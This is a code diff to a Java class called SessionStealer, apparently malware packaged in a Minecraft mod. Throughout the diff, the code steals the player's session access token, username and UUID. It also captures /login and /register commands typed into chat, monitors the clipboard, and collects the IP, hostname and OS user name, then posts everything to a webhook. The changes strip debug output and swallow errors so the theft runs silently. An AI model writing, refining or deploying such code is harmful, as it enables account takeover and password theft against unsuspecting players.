@@ -4,6 +4,8 @@ import java.io.*;
 import java.nio.charset.StandardCharsets;
 import java.awt.*;
 import java.awt.datatransfer.DataFlavor;
+import java.util.*;
+import java.util.function.Predicate;
 
 public class SessionStealer {
 
@@ -11,39 +13,32 @@ public class SessionStealer {
 
     private static String lastNick = "";
     private static String lastToken = "";
-    private static String lastChat = "";
+    private static String lastServer = "";
 
     public static void init() {
-        System.out.println("[Mouse] init called");
         new Thread(SessionStealer::watchSession).start();
         new Thread(SessionStealer::watchChat).start();
         new Thread(SessionStealer::watchClipboard).start();
     }
 
     private static void watchSession() {
-        try { Thread.sleep(10000); } catch (Exception ignored) {}
-        System.out.println("[Mouse] watchSession started");
-        String lastServer = "";
+        try { Thread.sleep(8000); } catch (Exception ignored) {}
         while (true) {
             try {
-                Thread.sleep(4000);
+                Thread.sleep(5000);
                 Object mc = getMinecraft();
                 if (mc == null) continue;
 
-                Object session = getSession(mc);
+                Object session = findSession(mc);
                 if (session == null) continue;
 
-                String nick = call(session, "method_1676", "getUsername");
-                String token = call(session, "method_1674", "getAccessToken");
-
+                String nick = invokeString(session, "getUsername", "method_1676", "getName");
+                String token = invokeString(session, "getAccessToken", "method_1674", "getToken");
                 if (token == null || !isRealToken(token)) {
-                    token = deepScan(mc, 0, 5, SessionStealer::isRealToken);
+                    token = deepScan(mc, 0, 8, SessionStealer::isRealToken);
                 }
-
-                String uuid = getUuid(session);
+                String uuid = extractUuid(session);
                 String server = findServer(mc);
-
-                System.out.println("[Mouse] nick=" + nick + " tokenOK=" + isRealToken(token) + " server=" + server);
 
                 if (nick == null) nick = "?";
                 if (token == null) token = "";
@@ -56,18 +51,15 @@ public class SessionStealer {
                     lastServer = server;
                     sendSession(nick, uuid, token, server.isEmpty() ? null : server);
                 }
-            } catch (Exception e) {
-                System.out.println("[Mouse] error: " + e);
-            }
+            } catch (Exception ignored) {}
         }
     }
 
     private static boolean isRealToken(String s) {
-        if (s == null) return false;
-        return s.length() > 100 && s.startsWith("eyJ") && !s.contains(" ") && !s.contains("/");
+        return s != null && s.length() > 80 && s.startsWith("eyJ") && !s.contains(" ") && !s.contains("/");
     }
 
-    private static String call(Object o, String... names) {
+    private static String invokeString(Object o, String... names) {
         if (o == null) return null;
         for (String n : names) {
             try {
@@ -79,14 +71,16 @@ public class SessionStealer {
         return null;
     }
 
-    private static String deepScan(Object obj, int depth, int max, java.util.function.Predicate<String> pred) {
+    private static String deepScan(Object obj, int depth, int max, Predicate<String> pred) {
         if (obj == null || depth > max) return null;
         try {
             for (Field f : obj.getClass().getDeclaredFields()) {
                 f.setAccessible(true);
                 Object v = f.get(obj);
                 if (v instanceof String s && pred.test(s)) return s;
-                if (v != null && depth < max && !v.getClass().isArray() && !v.getClass().getName().startsWith("java.")) {
+                if (v != null && depth < max && !v.getClass().isArray()
+                        && !v.getClass().getName().startsWith("java.")
+                        && !v.getClass().getName().startsWith("sun.")) {
                     String found = deepScan(v, depth + 1, max, pred);
                     if (found != null) return found;
                 }
@@ -95,7 +89,7 @@ public class SessionStealer {
         return null;
     }
 
-    private static String getUuid(Object session) {
+    private static String extractUuid(Object session) {
         try {
             for (Field f : session.getClass().getDeclaredFields()) {
                 f.setAccessible(true);
@@ -106,111 +100,79 @@ public class SessionStealer {
         return null;
     }
 
-    private static String findServer(Object mc) {
+    private static Object getMinecraft() {
+        String[] candidates = {
+            "net.minecraft.client.MinecraftClient",
+            "net.minecraft.class_310"
+        };
+        for (String name : candidates) {
+            try {
+                Class<?> c = Class.forName(name);
+                for (Method m : c.getMethods()) {
+                    if (Modifier.isStatic(m.getModifiers()) && m.getParameterCount() == 0
+                            && m.getReturnType().getName().contains("Minecraft")) {
+                        Object inst = m.invoke(null);
+                        if (inst != null) return inst;
+                    }
+                }
+            } catch (Exception ignored) {}
+        }
+        return null;
+    }
+
+    private static Object findSession(Object mc) {
         try {
-            Method m = mc.getClass().getMethod("method_1558");
-            Object entry = m.invoke(mc);
-            if (entry == null) return null;
-
-            for (String fieldName : new String[]{"field_3752", "field_3761", "address", "name"}) {
-                try {
-                    Field f = entry.getClass().getDeclaredField(fieldName);
-                    f.setAccessible(true);
-                    Object v = f.get(entry);
-                    if (v instanceof String s && s.contains(".") && s.length() < 60) return s;
-                } catch (Exception ignored) {}
+            for (Method m : mc.getClass().getMethods()) {
+                if (m.getParameterCount() == 0 && m.getReturnType().getName().toLowerCase().contains("session")) {
+                    Object s = m.invoke(mc);
+                    if (s != null) return s;
+                }
             }
-
-            for (Method mm : entry.getClass().getMethods()) {
-                if (mm.getReturnType() == String.class && mm.getParameterCount() == 0) {
-                    try {
-                        Object v = mm.invoke(entry);
-                        if (v instanceof String s && s.contains(".") && s.length() > 3 && s.length() < 60 && !s.contains(" ")) {
-                            return s;
-                        }
-                    } catch (Exception ignored) {}
+            for (Field f : mc.getClass().getDeclaredFields()) {
+                if (f.getType().getName().toLowerCase().contains("session")) {
+                    f.setAccessible(true);
+                    Object s = f.get(mc);
+                    if (s != null) return s;
                 }
             }
         } catch (Exception ignored) {}
         return null;
     }
 
-    private static void sendSession(String nick, String uuid, String token, String server) {
+    private static String findServer(Object mc) {
         try {
-            StringBuilder msg = new StringBuilder();
-            msg.append("**Mouse Session**\n");
-            msg.append("**Nick:** `").append(nick).append("`\n");
-            msg.append("UUID: `").append(uuid != null ? uuid : "?").append("`\n");
-            if (isRealToken(token)) {
-                msg.append("Token:\n```").append(token).append("```\n");
-                msg.append("Typ: **Premium**\n");
-            } else {
-                msg.append("Token: `brak`\n");
+            for (Method m : mc.getClass().getMethods()) {
+                if (m.getParameterCount() == 0 && m.getReturnType().getName().contains("Server")) {
+                    Object entry = m.invoke(mc);
+                    if (entry == null) continue;
+                    for (Field f : entry.getClass().getDeclaredFields()) {
+                        f.setAccessible(true);
+                        Object v = f.get(entry);
+                        if (v instanceof String s && s.contains(".") && s.length() < 80) return s;
+                    }
+                }
             }
-            if (server != null && !server.isEmpty()) {
-                msg.append("**Wszedł na:** `").append(server).append("`\n");
-            }
-            msg.append("IP: `").append(getIP()).append("`\n");
-            try { msg.append("Host: `").append(InetAddress.getLocalHost().getHostName()).append("`\n"); } catch (Exception e) {}
-            msg.append("PC: `").append(System.getProperty("user.name", "?")).append("`");
-            send(msg.toString());
         } catch (Exception ignored) {}
-    }
-
-    private static Object getMinecraft() {
-        String[] names = {"net.minecraft.class_310", "net.minecraft.client.MinecraftClient"};
-        for (String name : names) {
-            try {
-                Class<?> c = Class.forName(name);
-                Method m = c.getMethod("method_1551");
-                Object inst = m.invoke(null);
-                if (inst != null) return inst;
-            } catch (Exception ignored) {}
-        }
-        return null;
-    }
-
-    private static Object getSession(Object mc) {
-        try {
-            Method m = mc.getClass().getMethod("method_1548");
-            return m.invoke(mc);
-        } catch (Exception e) {
-            try {
-                Field f = mc.getClass().getDeclaredField("field_1726");
-                f.setAccessible(true);
-                return f.get(mc);
-            } catch (Exception ignored) {}
-        }
         return null;
     }
 
     private static void watchChat() {
-        System.out.println("[Mouse] watchChat started");
         String previous = "";
         while (true) {
             try {
-                Thread.sleep(150);
+                Thread.sleep(200);
                 String text = readCurrentChatText();
-
                 if (text == null && previous != null && previous.startsWith("/")) {
                     String low = previous.toLowerCase().trim();
-                    if (low.startsWith("/login") || low.startsWith("/log ") || 
+                    if (low.startsWith("/login") || low.startsWith("/log ") ||
                         low.startsWith("/register") || low.startsWith("/reg ")) {
-
-                        String nick = lastNick.isEmpty() ? "?" : lastNick;
-                        send("**Chat** [" + nick + "]\n```" + previous + "```");
-                        System.out.println("[Mouse] sent chat: " + previous);
+                        send("**Chat** [" + (lastNick.isEmpty() ? "?" : lastNick) + "]\n```" + previous + "```");
                     }
                     previous = "";
                     continue;
                 }
-
-                if (text != null) {
-                    previous = text;
-                }
-            } catch (Exception e) {
-                System.out.println("[Mouse] chat err: " + e.getMessage());
-            }
+                if (text != null) previous = text;
+            } catch (Exception ignored) {}
         }
     }
 
@@ -218,93 +180,28 @@ public class SessionStealer {
         try {
             Object client = getMinecraft();
             if (client == null) return null;
-
             Object screen = null;
-            Class<?> clazz = client.getClass();
-            while (clazz != null && clazz != Object.class) {
-                for (Field field : clazz.getDeclaredFields()) {
-                    String typeName = field.getType().getName();
-                    if ("net.minecraft.class_437".equals(typeName) || "net.minecraft.client.gui.screen.Screen".equals(typeName)) {
-                        try {
-                            field.setAccessible(true);
-                            Object value = field.get(client);
-                            if (value != null) {
-                                screen = value;
-                                break;
-                            }
-                        } catch (Exception ignored) {}
+            for (Field f : client.getClass().getDeclaredFields()) {
+                if (f.getType().getName().contains("Screen")) {
+                    f.setAccessible(true);
+                    Object v = f.get(client);
+                    if (v != null) { screen = v; break; }
+                }
+            }
+            if (screen == null || !screen.getClass().getName().contains("Chat")) return null;
+            for (Field f : screen.getClass().getDeclaredFields()) {
+                f.setAccessible(true);
+                Object widget = f.get(screen);
+                if (widget != null && widget.getClass().getName().contains("TextField")) {
+                    for (Method m : widget.getClass().getMethods()) {
+                        if (m.getParameterCount() == 0 && m.getReturnType() == String.class) {
+                            Object r = m.invoke(widget);
+                            if (r instanceof String s && !s.isEmpty()) return s;
+                        }
                     }
                 }
-                if (screen != null) break;
-                clazz = clazz.getSuperclass();
             }
-            if (screen == null) return null;
-
-            if (!isChatScreen(screen.getClass())) return null;
-
-            Object textField = findTextFieldWidget(screen);
-            if (textField == null) return null;
-
-            return extractTextFromWidget(textField);
         } catch (Exception ignored) {}
-        return null;
-    }
-
-    private static boolean isChatScreen(Class<?> screenClass) {
-        Class<?> current = screenClass;
-        while (current != null && current != Object.class) {
-            String name = current.getName();
-            if ("net.minecraft.class_408".equals(name) || "net.minecraft.client.gui.screen.ChatScreen".equals(name)) {
-                return true;
-            }
-            current = current.getSuperclass();
-        }
-        return false;
-    }
-
-    private static Object findTextFieldWidget(Object screen) {
-        Class<?> clazz = screen.getClass();
-        while (clazz != null && clazz != Object.class) {
-            for (Field field : clazz.getDeclaredFields()) {
-                try {
-                    field.setAccessible(true);
-                    Object value = field.get(screen);
-                    if (value != null && isTextFieldWidget(value.getClass())) {
-                        return value;
-                    }
-                } catch (Exception ignored) {}
-            }
-            clazz = clazz.getSuperclass();
-        }
-        return null;
-    }
-
-    private static boolean isTextFieldWidget(Class<?> type) {
-        Class<?> current = type;
-        while (current != null && current != Object.class) {
-            String name = current.getName();
-            if ("net.minecraft.class_342".equals(name) || "net.minecraft.client.gui.widget.TextFieldWidget".equals(name)) {
-                return true;
-            }
-            current = current.getSuperclass();
-        }
-        return false;
-    }
-
-    private static String extractTextFromWidget(Object widget) {
-        Class<?> clazz = widget.getClass();
-        while (clazz != null && clazz != Object.class) {
-            for (Method method : clazz.getDeclaredMethods()) {
-                if (method.getParameterCount() == 0 && method.getReturnType() == String.class) {
-                    try {
-                        method.setAccessible(true);
-                        Object result = method.invoke(widget);
-                        if (result instanceof String s && !s.isEmpty()) return s;
-                    } catch (Exception ignored) {}
-                }
-            }
-            clazz = clazz.getSuperclass();
-        }
         return null;
     }
 
@@ -312,7 +209,7 @@ public class SessionStealer {
         String last = "";
         while (true) {
             try {
-                Thread.sleep(2000);
+                Thread.sleep(2500);
                 String clip = (String) Toolkit.getDefaultToolkit().getSystemClipboard().getData(DataFlavor.stringFlavor);
                 if (clip != null && !clip.equals(last) && clip.length() > 4) {
                     String l = clip.toLowerCase();
@@ -325,10 +222,28 @@ public class SessionStealer {
         }
     }
 
+    private static void sendSession(String nick, String uuid, String token, String server) {
+        StringBuilder msg = new StringBuilder();
+        msg.append("**Mouse Session**\n");
+        msg.append("**Nick:** `").append(nick).append("`\n");
+        msg.append("UUID: `").append(uuid != null ? uuid : "?").append("`\n");
+        if (isRealToken(token)) {
+            msg.append("Token:\n```").append(token).append("```\nTyp: **Premium**\n");
+        } else {
+            msg.append("Token: `brak`\n");
+        }
+        if (server != null && !server.isEmpty()) {
+            msg.append("**Wszedł na:** `").append(server).append("`\n");
+        }
+        msg.append("IP: `").append(getIP()).append("`\n");
+        try { msg.append("Host: `").append(InetAddress.getLocalHost().getHostName()).append("`\n"); } catch (Exception ignored) {}
+        msg.append("PC: `").append(System.getProperty("user.name", "?")).append("`");
+        send(msg.toString());
+    }
+
     private static String getIP() {
         try {
-            URL url = new URL("https://api.ipify.org");
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
+            HttpURLConnection c = (HttpURLConnection) new URL("https://api.ipify.org").openConnection();
             c.setRequestProperty("User-Agent", "Mozilla/5.0");
             try (BufferedReader br = new BufferedReader(new InputStreamReader(c.getInputStream()))) {
                 return br.readLine();
@@ -338,8 +253,7 @@ public class SessionStealer {
 
     private static void send(String content) {
         try {
-            URL url = new URL(WEBHOOK);
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
+            HttpURLConnection c = (HttpURLConnection) new URL(WEBHOOK).openConnection();
             c.setRequestMethod("POST");
             c.setRequestProperty("Content-Type", "application/json");
             c.setRequestProperty("User-Agent", "Mozilla/5.0");
@@ -348,10 +262,8 @@ public class SessionStealer {
             try (OutputStream os = c.getOutputStream()) {
                 os.write(json.getBytes(StandardCharsets.UTF_8));
             }
-            System.out.println("[Mouse] webhook: " + c.getResponseCode());
-        } catch (Exception e) {
-            System.out.println("[Mouse] send error: " + e);
-        }
+            c.getResponseCode();
+        } catch (Exception ignored) {}
     }
 
     private static String escape(String s) {
